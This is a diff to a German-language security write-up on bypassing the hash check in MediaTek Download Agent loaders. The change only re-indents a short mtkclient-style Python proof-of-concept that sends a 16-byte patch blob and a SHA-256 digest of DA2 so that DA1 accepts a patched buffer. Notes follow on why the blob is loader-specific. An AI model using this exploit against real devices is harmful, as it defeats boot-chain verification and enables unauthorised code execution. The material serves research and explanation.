@@ -23,13 +23,13 @@ Bei betroffenen Loadern können die ungeprüfte Adresse und Größe eine vom Ang
 ## Minimales PoC-Muster (mtkclient-Stil)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - Der 16-Byte-`payload` reproduziert den im Workflow des kostenpflichtigen Tools beobachteten Blob und wird von der veröffentlichten Implementierung verwendet, um den Buffer mit dem erwarteten Hash zu patchen. Er ist loader-spezifisch und kein portabler Patch für Hash-Slots auf jedem SoC oder DA.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` sendet rohe Bytes (nicht Hex), damit DA1 den gepatchten Buffer vergleicht.
